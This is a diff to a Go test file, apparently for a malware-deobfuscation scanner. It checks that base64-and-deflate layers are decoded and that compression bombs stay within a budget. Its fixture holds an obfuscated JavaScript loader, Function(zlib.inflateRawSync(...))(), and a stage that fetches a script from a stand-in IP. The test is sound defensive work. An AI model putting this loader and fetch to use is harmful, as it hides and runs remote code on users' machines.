@@ -5,8 +5,10 @@ import (
 	"compress/flate"
 	"compress/gzip"
 	"compress/zlib"
+	"encoding/base64"
 	"errors"
 	"io"
+	"slices"
 	"strings"
 	"testing"
 )
@@ -60,5 +62,28 @@ func TestInflate(t *testing.T) {
 	}
 	if _, ok := InflatedText([]byte("plain text, no stream")); ok {
 		t.Error("plain text inflates")
+	}
+}
+
+// A stage deflated before its base64 (raw, zlib or gzip; either alphabet) is a decoded layer. The
+// inflates of one call make at most inflateBudget bytes: past runs that inflate to binary, a later
+// stream is not read.
+func TestDecodeLayersInflate(t *testing.T) {
+	stage := "require('https').get('http://198.51.100.61:8080/next.js')"
+	for _, kind := range []string{"raw", "zlib", "gzip"} {
+		for _, enc := range []*base64.Encoding{base64.RawURLEncoding, base64.StdEncoding} {
+			in := `Function(zlib.inflateRawSync(Buffer.from("` + enc.EncodeToString(compress(kind, []byte(stage))) + `","base64url")).toString())()`
+			if l := DecodeLayers(in, 3); !slices.Contains(l, stage) {
+				t.Errorf("%s: layers %q", kind, l)
+			}
+		}
+	}
+	bomb := base64.StdEncoding.EncodeToString(compress("raw", make([]byte, layerMax)))
+	tail := " " + base64.StdEncoding.EncodeToString(compress("raw", []byte(stage)))
+	if l := DecodeLayers(strings.Repeat(bomb+" ", 3)+tail, 1); !slices.Contains(l, stage) {
+		t.Errorf("within the budget: %q", l)
+	}
+	if l := DecodeLayers(strings.Repeat(bomb+" ", inflateBudget/layerMax)+tail, 1); len(l) != 0 {
+		t.Errorf("past the budget: %q", l)
 	}
 }
